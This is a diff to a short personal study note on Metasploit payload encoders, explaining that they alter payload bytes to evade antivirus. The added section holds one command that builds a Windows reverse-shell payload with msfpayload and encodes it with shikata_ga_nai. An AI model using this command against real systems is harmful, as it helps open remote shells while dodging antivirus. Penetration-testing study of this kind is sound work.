@@ -6,4 +6,10 @@ type: note
 ## Overview
 - The purpose is change the bytes of the payload without changing functionality
 - Encoders are used to evade antivirus in the past but modern anti virus can get past it
-- 
+
+## Selecting an Encoder
+
+
+```bash
+msfpayload windows/shell_reverse_tcp LHOST=127.0.0.1 LPORT=4444 R | msfencode -b '\x00' -f perl -e x86/shikata_ga_nai
+```
